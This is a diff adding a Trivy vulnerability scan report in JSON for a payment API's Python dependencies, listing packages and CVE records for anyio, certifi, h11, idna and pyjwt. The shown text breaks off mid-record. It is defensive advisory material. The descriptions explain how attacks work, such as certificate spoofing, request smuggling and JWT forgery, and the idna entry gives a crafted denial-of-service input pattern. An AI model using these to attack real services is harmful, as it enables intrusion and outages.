@@ -1,0 +1,2115 @@
+{
+  "SchemaVersion": 2,
+  "Trivy": {
+    "Version": "0.77.0"
+  },
+  "ReportID": "01a26af9-f60d-745e-858e-60e817cf3653",
+  "CreatedAt": "2026-12-12T15:58:16.0772863Z",
+  "ArtifactName": "payment-api\\sbom.cdx.json",
+  "ArtifactType": "cyclonedx",
+  "Results": [
+    {
+      "Target": "Python",
+      "Class": "lang-pkgs",
+      "Type": "python-pkg",
+      "Packages": [
+        {
+          "ID": "annotated-types@0.7.0",
+          "Name": "annotated-types",
+          "Identifier": {
+            "PURL": "pkg:pypi/annotated-types@0.7.0",
+            "UID": "668b9d54ec9e3af3",
+            "BOMRef": "pkg:pypi/annotated-types@0.7.0?package-id=bae972f82ed4f3cf"
+          },
+          "Version": "0.7.0"
+        },
+        {
+          "ID": "anyio@4.7.0",
+          "Name": "anyio",
+          "Identifier": {
+            "PURL": "pkg:pypi/anyio@4.7.0",
+            "UID": "1441e545d43b82b0",
+            "BOMRef": "pkg:pypi/anyio@4.7.0?package-id=6040c585fef9792c"
+          },
+          "Version": "4.7.0"
+        },
+        {
+          "ID": "certifi@2024.8.30",
+          "Name": "certifi",
+          "Identifier": {
+            "PURL": "pkg:pypi/certifi@2024.8.30",
+            "UID": "dbc9864003125509",
+            "BOMRef": "pkg:pypi/certifi@2024.8.30?package-id=d113d8fd12230777"
+          },
+          "Version": "2024.8.30"
+        },
+        {
+          "ID": "click@8.1.7",
+          "Name": "click",
+          "Identifier": {
+            "PURL": "pkg:pypi/click@8.1.7",
+            "UID": "f7a9a6d2345360a7",
+            "BOMRef": "pkg:pypi/click@8.1.7?package-id=3acad7147de77c58"
+          },
+          "Version": "8.1.7"
+        },
+        {
+          "ID": "colour-utils@1.2.1",
+          "Name": "colour-utils",
+          "Identifier": {
+            "PURL": "pkg:pypi/colour-utils@1.2.1",
+            "UID": "95544dd51a3a11ea",
+            "BOMRef": "pkg:pypi/colour-utils@1.2.1?package-id=58051341cecf9270"
+          },
+          "Version": "1.2.1"
+        },
+        {
+          "ID": "fastapi@0.115.6",
+          "Name": "fastapi",
+          "Identifier": {
+            "PURL": "pkg:pypi/fastapi@0.115.6",
+            "UID": "e143f5b82c9eac84",
+            "BOMRef": "pkg:pypi/fastapi@0.115.6?package-id=a7afacadfe572b18"
+          },
+          "Version": "0.115.6"
+        },
+        {
+          "ID": "h11@0.14.0",
+          "Name": "h11",
+          "Identifier": {
+            "PURL": "pkg:pypi/h11@0.14.0",
+            "UID": "396a3c8a22796752",
+            "BOMRef": "pkg:pypi/h11@0.14.0?package-id=326f617b127f51aa"
+          },
+          "Version": "0.14.0"
+        },
+        {
+          "ID": "httpcore@1.0.7",
+          "Name": "httpcore",
+          "Identifier": {
+            "PURL": "pkg:pypi/httpcore@1.0.7",
+            "UID": "712f6826e9dbfaff",
+            "BOMRef": "pkg:pypi/httpcore@1.0.7?package-id=fa70d5d79e1cd4de"
+          },
+          "Version": "1.0.7"
+        },
+        {
+          "ID": "httpx@0.27.2",
+          "Name": "httpx",
+          "Identifier": {
+            "PURL": "pkg:pypi/httpx@0.27.2",
+            "UID": "90aeb60aa940cf1b",
+            "BOMRef": "pkg:pypi/httpx@0.27.2?package-id=ee9e47bf2e3eee51"
+          },
+          "Version": "0.27.2"
+        },
+        {
+          "ID": "idna@3.10",
+          "Name": "idna",
+          "Identifier": {
+            "PURL": "pkg:pypi/idna@3.10",
+            "UID": "3b01c854de0e1852",
+            "BOMRef": "pkg:pypi/idna@3.10?package-id=d9b71cd2cb432a4d"
+          },
+          "Version": "3.10"
+        },
+        {
+          "ID": "pydantic@2.10.3",
+          "Name": "pydantic",
+          "Identifier": {
+            "PURL": "pkg:pypi/pydantic@2.10.3",
+            "UID": "de1ec0ba2cc6e359",
+            "BOMRef": "pkg:pypi/pydantic@2.10.3?package-id=d6096b255a203fec"
+          },
+          "Version": "2.10.3"
+        },
+        {
+          "ID": "pydantic-core@2.27.1",
+          "Name": "pydantic-core",
+          "Identifier": {
+            "PURL": "pkg:pypi/pydantic-core@2.27.1",
+            "UID": "a21574717ce4fd71",
+            "BOMRef": "pkg:pypi/pydantic-core@2.27.1?package-id=b9889ba227d324b0"
+          },
+          "Version": "2.27.1"
+        },
+        {
+          "ID": "pyjwt@2.10.1",
+          "Name": "pyjwt",
+          "Identifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "Version": "2.10.1"
+        },
+        {
+          "ID": "sniffio@1.3.1",
+          "Name": "sniffio",
+          "Identifier": {
+            "PURL": "pkg:pypi/sniffio@1.3.1",
+            "UID": "fdfd132999674727",
+            "BOMRef": "pkg:pypi/sniffio@1.3.1?package-id=086821bf8480130a"
+          },
+          "Version": "1.3.1"
+        },
+        {
+          "ID": "starlette@0.41.3",
+          "Name": "starlette",
+          "Identifier": {
+            "PURL": "pkg:pypi/starlette@0.41.3",
+            "UID": "1a47b41da043cd58",
+            "BOMRef": "pkg:pypi/starlette@0.41.3?package-id=2299e7a14c11b7ae"
+          },
+          "Version": "0.41.3"
+        },
+        {
+          "ID": "typing-extensions@4.12.2",
+          "Name": "typing-extensions",
+          "Identifier": {
+            "PURL": "pkg:pypi/typing-extensions@4.12.2",
+            "UID": "95bd0d69c15f5d89",
+            "BOMRef": "pkg:pypi/typing-extensions@4.12.2?package-id=2877669b10ce6993"
+          },
+          "Version": "4.12.2"
+        },
+        {
+          "ID": "uvicorn@0.32.1",
+          "Name": "uvicorn",
+          "Identifier": {
+            "PURL": "pkg:pypi/uvicorn@0.32.1",
+            "UID": "7a8d7a735771708d",
+            "BOMRef": "pkg:pypi/uvicorn@0.32.1?package-id=fac2bccace5e7e93"
+          },
+          "Version": "0.32.1"
+        }
+      ],
+      "Vulnerabilities": [
+        {
+          "VulnerabilityID": "CVE-2026-63374",
+          "VendorIDs": [
+            "GHSA-82r6-8w77-94w6"
+          ],
+          "PkgID": "anyio@4.7.0",
+          "PkgName": "anyio",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/anyio@4.7.0",
+            "UID": "1441e545d43b82b0",
+            "BOMRef": "pkg:pypi/anyio@4.7.0?package-id=6040c585fef9792c"
+          },
+          "InstalledVersion": "4.7.0",
+          "FixedVersion": "4.14.2",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-63374",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:1fa1c0503893d45b359672dbda46654aaa7db58198ca65b9757ce26638bd223d",
+          "Title": "anyio: AnyIO: TLS certificate spoofing via improper internationalized domain name encoding",
+          "Description": "AnyIO is a high level asynchronous concurrency and networking framework that works on top of either Trio or asyncio. Prior to 4.14.2, connect_tcp() and TLSStream.wrap() can validate internationalized host names after the standard library converts them with IDNA 2003 instead of IDNA 2008. When a connection to a non-ASCII domain is hijacked or redirected, an attacker can obtain a legitimate certificate for the different ASCII hostname produced by IDNA 2003 and present it to the client, causing the malicious endpoint's certificate to validate. This issue is fixed in version 4.14.2.",
+          "Severity": "CRITICAL",
+          "CweIDs": [
+            "CWE-295",
+            "CWE-297"
+          ],
+          "VendorSeverity": {
+            "ghsa": 4,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V40Vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N",
+              "V40Score": 9.3
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-63374",
+            "https://advisory.echohq.com/cve/CVE-2026-63374",
+            "https://github.com/advisories/GHSA-82r6-8w77-94w6",
+            "https://github.com/agronholm/anyio",
+            "https://github.com/agronholm/anyio/commit/68f58915f82d9be8109ebbbd8f5d70577d43f2ce",
+            "https://github.com/agronholm/anyio/pull/1208",
+            "https://github.com/agronholm/anyio/releases/tag/4.14.2",
+            "https://github.com/agronholm/anyio/security/advisories/GHSA-82r6-8w77-94w6",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-63374",
+            "https://www.cve.org/CVERecord?id=CVE-2026-63374"
+          ],
+          "PublishedDate": "2026-09-22T16:17:50.68Z",
+          "LastModifiedDate": "2026-09-28T17:17:50.357Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-64847",
+          "VendorIDs": [
+            "GHSA-5p39-cfhj-2xmp"
+          ],
+          "PkgID": "anyio@4.7.0",
+          "PkgName": "anyio",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/anyio@4.7.0",
+            "UID": "1441e545d43b82b0",
+            "BOMRef": "pkg:pypi/anyio@4.7.0?package-id=6040c585fef9792c"
+          },
+          "InstalledVersion": "4.7.0",
+          "FixedVersion": "4.14.2",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-64847",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:6be71882225a3d5fe98bbe634039a0b717aded07cd253639e28b3194dd874e5a",
+          "Title": "anyio: AnyIO: Denial of Service due to undrained stderr in process-pool workers",
+          "Description": "AnyIO is a high level asynchronous concurrency and networking framework that works on top of either Trio or asyncio. Prior to 4.14.2, AnyIO starts process-pool workers with standard error connected to a pipe that the parent never drains, even though the documented behavior redirects all three standard streams. Worker code that writes enough attacker-influenced data to sys.stderr can fill the pipe and block before returning the standard-output protocol response, causing the awaiting process-pool call to remain blocked indefinitely. Applications that run untrusted or faulty worker code capable of producing substantial standard-error output are affected. This issue is fixed in version 4.14.2.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-770"
+          ],
+          "VendorSeverity": {
+            "ghsa": 2,
+            "redhat": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V40Vector": "CVSS:4.0/AV:L/AC:L/AT:N/PR:L/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
+              "V40Score": 6.8
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H",
+              "V3Score": 5.5
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2026-64847",
+            "https://advisory.echohq.com/cve/CVE-2026-64847",
+            "https://github.com/advisories/GHSA-5p39-cfhj-2xmp",
+            "https://github.com/agronholm/anyio",
+            "https://github.com/agronholm/anyio/commit/f1b7301c8264b0d2e8d24a5788fd29e93dea4040",
+            "https://github.com/agronholm/anyio/commit/f1b7301c8264b0d2e8d24a5788fd29e93dea4040%20%284.14.2%29",
+            "https://github.com/agronholm/anyio/pull/1207",
+            "https://github.com/agronholm/anyio/releases/tag/4.14.2",
+            "https://github.com/agronholm/anyio/security/advisories/GHSA-5p39-cfhj-2xmp",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-64847",
+            "https://www.cve.org/CVERecord?id=CVE-2026-64847"
+          ],
+          "PublishedDate": "2026-09-18T18:17:10.93Z",
+          "LastModifiedDate": "2026-09-24T21:25:27.05Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-144304",
+          "VendorIDs": [
+            "GHSA-6q48-6c7w-9gw2"
+          ],
+          "PkgID": "certifi@2024.8.30",
+          "PkgName": "certifi",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/certifi@2024.8.30",
+            "UID": "dbc9864003125509",
+            "BOMRef": "pkg:pypi/certifi@2024.8.30?package-id=d113d8fd12230777"
+          },
+          "InstalledVersion": "2024.8.30",
+          "FixedVersion": "2026.10.18",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-144304",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:7992f6d553eb3cadd6c0686e8591ca2890ee13b2d26f519572ace87265ef69eb",
+          "Title": "python-certifi: Certifi: Distrust eMudhra intermediate CA certificates due to security concerns",
+          "Description": "Certifi is a curated collection of Root Certificates for validating the trustworthiness of SSL certificates while verifying the identity of TLS hosts. From 2019.03.09 until 2026.10.18, the certifi root certificate store included emSign root certificates with intermediates revoked after key compromise. An attacker able to intercept network traffic and present a certificate chaining through the compromised hierarchy could impersonate a trusted TLS host, exposing or altering protected communications. This issue is fixed in version 2026.10.18.",
+          "Severity": "CRITICAL",
+          "CweIDs": [
+            "CWE-295"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "ghsa": 4,
+            "redhat": 4,
+            "rocky": 4
+          },
+          "CVSS": {
+            "ghsa": {
+              "V40Vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N",
+              "V40Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:N",
+              "V3Score": 6.8
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:103211",
+            "https://access.redhat.com/errata/RHSA-2026:104712",
+            "https://access.redhat.com/security/cve/CVE-2026-144304",
+            "https://bugzilla.redhat.com/2558237",
+            "https://bugzilla.redhat.com/2563296",
+            "https://bugzilla.redhat.com/2563310",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2558237",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2563296",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2563310",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-144304",
+            "https://discuss.python.org/t/information-for-python-users-regarding-emudhra-emsign-ca-certificate-security-incident/109576",
+            "https://emudhra.we-have-a-problem.com",
+            "https://emudhra.we-have-a-problem.com/",
+            "https://errata.almalinux.org/10/ALSA-2026-104712.html",
+            "https://errata.rockylinux.org/RLSA-2026:103211",
+            "https://github.com/certifi/python-certifi",
+            "https://github.com/certifi/python-certifi/commit/5cb238caeeb6c30ec1a7309ad3e16a5aa7b10ce8",
+            "https://github.com/certifi/python-certifi/issues/440",
+            "https://github.com/certifi/python-certifi/pull/437",
+            "https://github.com/certifi/python-certifi/releases/tag/2026.10.18",
+            "https://github.com/certifi/python-certifi/security/advisories/GHSA-6q48-6c7w-9gw2",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-144304",
+            "https://www.cve.org/CVERecord?id=CVE-2026-144304"
+          ],
+          "PublishedDate": "2026-12-03T18:17:27.08Z",
+          "LastModifiedDate": "2026-12-08T05:18:56.933Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2025-43859",
+          "VendorIDs": [
+            "GHSA-vqfr-h8mv-ghfj"
+          ],
+          "PkgID": "h11@0.14.0",
+          "PkgName": "h11",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/h11@0.14.0",
+            "UID": "396a3c8a22796752",
+            "BOMRef": "pkg:pypi/h11@0.14.0?package-id=326f617b127f51aa"
+          },
+          "InstalledVersion": "0.14.0",
+          "FixedVersion": "0.16.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2025-43859",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:374477fd73f719d4dc80e38bc336a2e2babbfa61c6c5232d9a35adf84c2dbb7a",
+          "Title": "h11: h11 accepts some malformed Chunked-Encoding bodies",
+          "Description": "h11 is a Python implementation of HTTP/1.1. Prior to version 0.16.0, a leniency in h11's parsing of line terminators in chunked-coding message bodies can lead to request smuggling vulnerabilities under certain conditions. This issue has been patched in version 0.16.0. Since exploitation requires the combination of buggy h11 with a buggy (reverse) proxy, fixing either component is sufficient to mitigate this issue.",
+          "Severity": "CRITICAL",
+          "CweIDs": [
+            "CWE-444"
+          ],
+          "VendorSeverity": {
+            "ghsa": 4,
+            "redhat": 3,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/security/cve/CVE-2025-43859",
+            "https://advisory.echohq.com/cve/CVE-2025-43859",
+            "https://github.com/advisories/GHSA-vqfr-h8mv-ghfj",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/h11/PYSEC-2026-348.yaml",
+            "https://github.com/python-hyper/h11",
+            "https://github.com/python-hyper/h11/commit/114803a29ce50116dc47951c690ad4892b1a36ed",
+            "https://github.com/python-hyper/h11/security/advisories/GHSA-vqfr-h8mv-ghfj",
+            "https://nvd.nist.gov/vuln/detail/CVE-2025-43859",
+            "https://pypi.org/project/h11",
+            "https://ubuntu.com/security/notices/USN-7503-1",
+            "https://www.cve.org/CVERecord?id=CVE-2025-43859"
+          ],
+          "PublishedDate": "2025-04-24T19:15:47.06Z",
+          "LastModifiedDate": "2026-06-17T09:24:39.58Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-45409",
+          "VendorIDs": [
+            "GHSA-65pc-fj4g-8rjx"
+          ],
+          "PkgID": "idna@3.10",
+          "PkgName": "idna",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/idna@3.10",
+            "UID": "3b01c854de0e1852",
+            "BOMRef": "pkg:pypi/idna@3.10?package-id=d9b71cd2cb432a4d"
+          },
+          "InstalledVersion": "3.10",
+          "FixedVersion": "3.15",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-45409",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:42697823af58b3aa4d33e333f42187aaf6a6f4fa332b0dba7863db367a2ceeee",
+          "Title": "python-idna: idna: Denial of Service via specially crafted long inputs",
+          "Description": "Internationalized Domain Names in Applications (IDNA) for Python provides support for Internationalized Domain Names in Applications (IDNA) and Unicode IDNA Compatibility Processing. In versions prior to 3.15, payloads such as `\"\\u0660\" * N` or `\"\\u30fb\" * N + \"\\u6f22\"` utilize the `valid_contexto` function prior to length rejection, and for high values of `N` will take a long time to process. This is the same issue as CVE-2024-3651, however the original remediation in 2024 was not a complete fix. A specially crafted argument to the `idna.encode()` function could consume significant resources. This may lead to a denial-of-service. Starting in version 3.14, the function rejects long inputs as soon as practicable prior to any further processing to minimize resource consumption. In version 3.15, this approach was extended to lesser used alternate functions (i.e. per-label conversions and codec support). A workaround is available. Domain names cannot exceed 253 characters in length. If this length limit is enforced prior to passing the domain to the `idna.encode()` function, it should no longer consume significant resources. This is triggered by arbitrarily large inputs that would not occur in normal usage, but may be passed to the library assuming there is no preliminary input validation by the higher-level application.",
+          "Severity": "MEDIUM",
+          "CweIDs": [
+            "CWE-1333"
+          ],
+          "VendorSeverity": {
+            "alma": 2,
+            "amazon": 2,
+            "ghsa": 2,
+            "nvd": 2,
+            "oracle-oval": 2,
+            "redhat": 2,
+            "rocky": 2,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V40Vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N",
+              "V3Score": 5.3,
+              "V40Score": 6.9
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+              "V3Score": 5.3
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:54290",
+            "https://access.redhat.com/security/cve/CVE-2026-45409",
+            "https://bugzilla.redhat.com/2485616",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2485616",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-45409",
+            "https://errata.almalinux.org/8/ALSA-2026-54290.html",
+            "https://errata.rockylinux.org/RLSA-2026:54290",
+            "https://github.com/kjd/idna",
+            "https://github.com/kjd/idna/security/advisories/GHSA-65pc-fj4g-8rjx",
+            "https://github.com/pypa/advisory-database/tree/main/vulns/idna/PYSEC-2026-215.yaml",
+            "https://linux.oracle.com/cve/CVE-2026-45409.html",
+            "https://linux.oracle.com/errata/ELSA-2026-54484.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-45409",
+            "https://ubuntu.com/security/notices/USN-8549-1",
+            "https://www.cve.org/CVERecord?id=CVE-2026-45409"
+          ],
+          "PublishedDate": "2026-06-05T23:16:43.343Z",
+          "LastModifiedDate": "2026-07-23T07:10:00.113Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102268",
+          "VendorIDs": [
+            "GHSA-ffc3-869f-jxw9"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102268",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:9809096ed4506c42eac69b60a406479ab3808d29b8755d93b9dde9d1e60d8651",
+          "Title": "pyjwt: PyJWT: Authentication bypass via improper public key validation",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, is_pem_format in jwt/utils.py is affected because is_pem_format does not recognize every PEM representation accepted by the cryptography loader. This occurs when an application mixes HMAC and asymmetric algorithms and supplies a mutated public-key PEM as raw key bytes. As a result, HMACAlgorithm.prepare_key treats the unrecognized asymmetric public key as an HMAC secret. Consequently, an attacker who knows the public key can forge authenticated HMAC tokens. This issue is fixed in version 2.14.0.",
+          "Severity": "CRITICAL",
+          "CweIDs": [
+            "CWE-347"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "amazon": 3,
+            "azure": 4,
+            "ghsa": 4,
+            "oracle-oval": 4,
+            "photon": 4,
+            "redhat": 4,
+            "rocky": 4,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:98612",
+            "https://access.redhat.com/security/cve/CVE-2026-102268",
+            "https://advisory.echohq.com/cve/CVE-2026-102268",
+            "https://bugzilla.redhat.com/2542671",
+            "https://bugzilla.redhat.com/2542685",
+            "https://bugzilla.redhat.com/2542687",
+            "https://bugzilla.redhat.com/2542690",
+            "https://bugzilla.redhat.com/2542695",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542671",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542685",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542687",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542690",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542695",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102266",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102267",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102268",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102271",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102272",
+            "https://errata.almalinux.org/10/ALSA-2026-98612.html",
+            "https://errata.rockylinux.org/RLSA-2026:98612",
+            "https://github.com/jpadilla/pyjwt",
+            "https://github.com/jpadilla/pyjwt/commit/8b4e233a22206b34ec1186e912e75c0b2396ac07",
+            "https://github.com/jpadilla/pyjwt/releases/tag/2.14.0",
+            "https://github.com/jpadilla/pyjwt/security/advisories/GHSA-ffc3-869f-jxw9",
+            "https://linux.oracle.com/cve/CVE-2026-102268.html",
+            "https://linux.oracle.com/errata/ELSA-2026-98612.html",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-102268",
+            "https://ubuntu.com/security/notices/USN-8916-1",
+            "https://ubuntu.com/security/notices/USN-8916-2",
+            "https://www.cve.org/CVERecord?id=CVE-2026-102268"
+          ],
+          "PublishedDate": "2026-09-28T21:17:14.6Z",
+          "LastModifiedDate": "2026-10-07T20:25:03.03Z"
+        },
+        {
+          "VulnerabilityID": "CVE-2026-102267",
+          "VendorIDs": [
+            "GHSA-9v7f-9g4p-ffgj"
+          ],
+          "PkgID": "pyjwt@2.10.1",
+          "PkgName": "pyjwt",
+          "PkgIdentifier": {
+            "PURL": "pkg:pypi/pyjwt@2.10.1",
+            "UID": "9d185ae0c664505b",
+            "BOMRef": "pkg:pypi/pyjwt@2.10.1?package-id=3ad5c4c37aa32290"
+          },
+          "InstalledVersion": "2.10.1",
+          "FixedVersion": "2.14.0",
+          "Status": "fixed",
+          "SeveritySource": "ghsa",
+          "PrimaryURL": "https://avd.aquasec.com/nvd/cve-2026-102267",
+          "DataSource": {
+            "ID": "ghsa",
+            "Name": "GitHub Security Advisory pip",
+            "URL": "https://github.com/advisories?query=type%3Areviewed+ecosystem%3Apip"
+          },
+          "Fingerprint": "sha256:d515813f5b8839e3a0e81e605098efb5ffdafa72581b6f94b025d4f73b11bb97",
+          "Title": "pyjwt: pyjwt: Verification key substitution via unvalidated JWKS redirects",
+          "Description": "PyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT PyJWKClient is affected because redirect destinations are not revalidated against the JWKS trust boundary. This occurs when a configured trusted JWKS endpoint returns an attacker-influenced redirect. As a result, PyJWKClient follows the redirect and consumes the redirected response as key material. Consequently, forwarded credentials may be disclosed or verification keys may be substituted. This issue is fixed in version 2.14.0.",
+          "Severity": "HIGH",
+          "CweIDs": [
+            "CWE-200",
+            "CWE-345",
+            "CWE-918"
+          ],
+          "VendorSeverity": {
+            "alma": 4,
+            "amazon": 3,
+            "azure": 3,
+            "ghsa": 3,
+            "nvd": 4,
+            "oracle-oval": 4,
+            "photon": 4,
+            "redhat": 3,
+            "rocky": 4,
+            "ubuntu": 2
+          },
+          "CVSS": {
+            "ghsa": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            },
+            "nvd": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 9.1
+            },
+            "redhat": {
+              "V3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+              "V3Score": 7.4
+            }
+          },
+          "References": [
+            "https://access.redhat.com/errata/RHSA-2026:98612",
+            "https://access.redhat.com/security/cve/CVE-2026-102267",
+            "https://bugzilla.redhat.com/2542671",
+            "https://bugzilla.redhat.com/2542685",
+            "https://bugzilla.redhat.com/2542687",
+            "https://bugzilla.redhat.com/2542690",
+            "https://bugzilla.redhat.com/2542695",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542671",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542685",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542687",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542690",
+            "https://bugzilla.redhat.com/show_bug.cgi?id=2542695",
+            "https://creativecommons.org/licenses/by/4.0/",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102266",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102267",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102268",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102271",
+            "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2026-102272",
+            "https://errata.almalinux.org/10/ALSA-2026-98612.html",
+            "https://errata.rockylinux.org/RLSA-2026:98612",
+            "https://github.com/jpadilla/pyjwt",
